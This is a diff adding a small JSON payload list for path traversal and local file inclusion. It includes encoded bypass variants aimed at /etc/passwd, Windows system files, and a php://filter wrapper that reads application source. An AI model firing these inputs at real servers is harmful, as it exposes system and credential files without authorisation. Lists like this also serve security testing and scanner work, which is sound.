@@ -1,0 +1,17 @@
+{
+  "basic": [
+    "../../../../etc/passwd",
+    "..\\..\\..\\windows\\win.ini",
+    "/etc/passwd"
+  ],
+  "encoding_bypasses": [
+    "..%2f..%2f..%2fetc/passwd",
+    "..%252f..%252f..%252fetc/passwd",
+    "..%c0%af..%c0%afetc/passwd"
+  ],
+  "platform_variants": [
+    "....//....//etc/passwd",
+    "..\\..\\..\\boot.ini",
+    "php://filter/convert.base64-encode/resource=index.php"
+  ]
+}
